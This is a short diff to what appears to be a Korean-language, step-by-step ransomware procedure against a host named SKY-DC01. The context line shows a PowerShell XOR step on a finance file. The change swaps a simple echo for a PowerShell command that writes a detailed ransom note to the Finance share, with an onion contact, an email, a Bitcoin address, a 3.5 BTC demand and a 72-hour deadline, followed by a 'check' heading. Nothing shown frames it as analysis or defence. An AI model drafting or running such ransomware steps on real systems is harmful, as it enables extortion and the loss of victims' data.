@@ -125,7 +125,7 @@ powershell -Command "$k=0x5B; $f='\\SKY-DC01\C$\Finance\skygroup_settlement_2026
 랜섬노트 생성:
 
 ```
-echo === SKYLOCK RANSOMWARE === > \\SKY-DC01\C$\Finance\README_SKYLOCK.txt
+powershell -Command "'=== SKYLOCK ===`r`nAll files have been encrypted with AES-256.`r`nDo not attempt to decrypt — you will destroy your data.`r`nYour ID: SKL-4A7F-91DC-003B`r`nContact: http://skylockqz3g7bvyp4lrejoi5e6mncge3rk7p2wbdqy.onion`r`nBackup: skylock.decrypt@tutamail.com`r`nTransfer 3.5 BTC to: bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4`r`nDeadline: 72 hours. After that, price doubles.`r`n=== SKYLOCK ===' | Out-File '\\SKY-DC01\C$\Finance\README_SKYLOCK.txt' -Encoding utf8"
 ```
 
 확인:
